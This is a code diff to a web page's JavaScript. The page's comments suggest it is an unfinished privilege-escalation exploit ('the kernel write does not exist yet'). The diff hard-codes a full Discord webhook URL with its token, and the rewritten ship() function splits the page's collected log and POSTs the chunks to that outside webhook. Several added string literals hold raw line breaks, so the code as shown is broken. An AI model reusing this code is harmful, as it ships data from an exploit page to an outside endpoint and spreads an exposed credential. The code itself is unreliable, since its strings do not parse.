@@ -65,6 +65,7 @@ a{color:#8ab4ff;text-decoration:none}
    It does not escalate. The kernel write does not exist yet. */
 
 var $ = function(i){ return document.getElementById(i) };
+var URL_ = 'https://discord.com/api/webhooks/1578447713643790368/KOofo3KLjrIB3yGLhjZvywEF7oeaH-Ec0cBIZfbxnEfpoHWAmBpJrA5l8eYei9aAmZQP';
 var LOG = [];
 var ENDED = false;
 
@@ -80,15 +81,39 @@ function setState(k,t){ $('dot').className='dot '+(k||''); $('state').textConten
 function cursor(){ var c=document.createElement('span'); c.className='cursor'; $('log').appendChild(c) }
 function kindOf(o){ try{ return Object.prototype.toString.call(o) }catch(e){ return '?' } }
 
+function chunkText(s,n){
+  var out=[], lines=String(s).split('
+'), cur='';
+  for(var i=0;i<lines.length;i++){
+    var l=lines[i];
+    while(l.length>n){ if(cur){out.push(cur);cur=''} out.push(l.slice(0,n)); l=l.slice(n) }
+    if(!cur){ cur=l }
+    else if(cur.length+1+l.length>n){ out.push(cur); cur=l }
+    else { cur+='
+'+l }
+  }
+  if(cur) out.push(cur);
+  return out.length?out:[''];
+}
+
 function ship(reason){
   if(ENDED) return; ENDED=true;
-  var body=LOG.join('\n');
-  if(body.length>1750) body=body.slice(body.length-1750);
-  try{
-    fetch('https://discord.com/api/webhooks/1578447713643790368/KOofo3KLjrIB3yGLhjZvywEF7oeaH-Ec0cBIZfbxnEfpoHWAmBpJrA5l8eYei9aAmZQP',
-      {method:'POST',headers:{'Content-Type':'application/json'},
-       body:JSON.stringify({content:'```\n'+reason+'\n'+body+'\n```'}),keepalive:true}).catch(function(){});
-  }catch(e){}
+  var parts=chunkText(LOG.join('
+'),1700).slice(0,10);
+  var i=0;
+  (function step(){
+    if(i>=parts.length) return;
+    var head=reason+' ['+(i+1)+'/'+parts.length+']';
+    var body=parts[i]; i++;
+    try{
+      fetch(URL_,{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({content:'```
+'+head+'
+'+body+'
+```'})}).catch(function(){});
+    }catch(e){}
+    setTimeout(step,800);
+  })();
 }
 
 /* read the pixel at (x,y) out of a canvas by serialising and decoding it */
